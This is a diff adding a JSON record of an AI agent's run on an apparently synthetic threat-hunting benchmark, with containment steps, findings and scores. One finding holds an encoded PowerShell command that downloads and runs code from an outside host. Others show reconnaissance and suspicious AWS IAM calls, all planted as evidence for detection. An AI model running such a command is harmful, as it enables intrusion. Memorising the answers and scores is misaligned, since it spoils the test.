+ "n_steps": 12,
+ "episode_wall_s": 249.01,
+ "first_gold_row_step": 3,
+ "containment": [
+  {
+   "step": 10,
+   "tool": "isolate_host",
+   "arg": "WS1"
+  },
+  {
+   "step": 11,
+   "tool": "disable_account",
+   "arg": "jdoe@acme.example"
+  }
+ ],
+ "final": {
+  "action": "answer",
+  "findings": [
+   {
+    "event_time": "2026-01-08T10:00:00Z",
+    "host": "203.0.113.7",
+    "process_command_line": "sts:GetSessionToken (event_uid=api-needle-0, aws_region=us-east-1, mfa_present=True, mfa_value=False)",
+    "user": "arn:aws:iam::123456789012:user/jdoe"
+   },
+   {
+    "event_time": "2026-01-08T10:05:00Z",
+    "host": "WS1",
+    "process_command_line": "powershell.exe -NoProfile -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAcwA6AC8ALwBjAGQAbgAtAHQAZQBsAGUAbQBlAHQAcgB5AC0AcwB5AG4AYwAuAG4AZQB0AC8AcwAnACkA",
+    "user": "S-1-5-21-3623811015-3361044348-30300820-1107"
+   },
+   {
+    "event_time": "2026-01-08T10:30:00Z",
+    "host": "WS1",
+    "process_command_line": "cmd.exe /c whoami /all",
+    "user": "S-1-5-21-3623811015-3361044348-30300820-1107"
+   },
+   {
+    "event_time": "2026-01-08T11:20:00Z",
+    "host": "203.0.113.7",
+    "process_command_line": "iam:AttachUserPolicy (event_uid=api-needle-nomfa, aws_region=us-east-1, mfa_present=False, mfa_value=None)",
+    "user": "arn:aws:iam::123456789012:user/jdoe"
+   },
+   {
+    "event_time": "2026-01-08T11:30:00Z",
+    "host": "203.0.113.7",
+    "process_command_line": "sts:AssumeRole (event_uid=api-needle-assumerole, aws_region=us-east-1, mfa_present=True, mfa_value=False)",
+    "user": "arn:aws:sts::123456789012:assumed-role/AdminRole/jdoe-session"
+   }
+  ],
+  "verdict": "malicious"
+ },
+ "score": {
+  "verdict": "malicious",
+  "n_findings": 5,
+  "matched": 3,
+  "k": 3,
+  "recall": 1.0,
+  "matched_strict": 0,
+  "recall_strict": 0.0,
+  "over_trigger": null,
+  "containment_calls": 2,
+  "containment_before_evidence": false,
+  "silent_wrong": false,
+  "silent_wrong_strict": true,
+  "loud": false
+ },
+ "agy_version": "1.5.26",
+ "agy_models_line": "gemini-4-hydrogen-high\tGemini 4 Hydrogen (High)",
+ "agy_models_checked_at": "2026-12-09T16:09:39-0500",
+ "stratum": "testbed-synthetic",
+ "kind": "positive",
+ "level": 1,
+ "attempt": 1,
+ "seed": 20261208,
+ "manifest_sha256": "750ba1c7a8c037f29124cbd8fbf07d633b2706ab280654bd11fff2732ea51ef5",
+ "seq": 400,
+ "started_at": "2026-12-09T16:53:54-0500"
+}
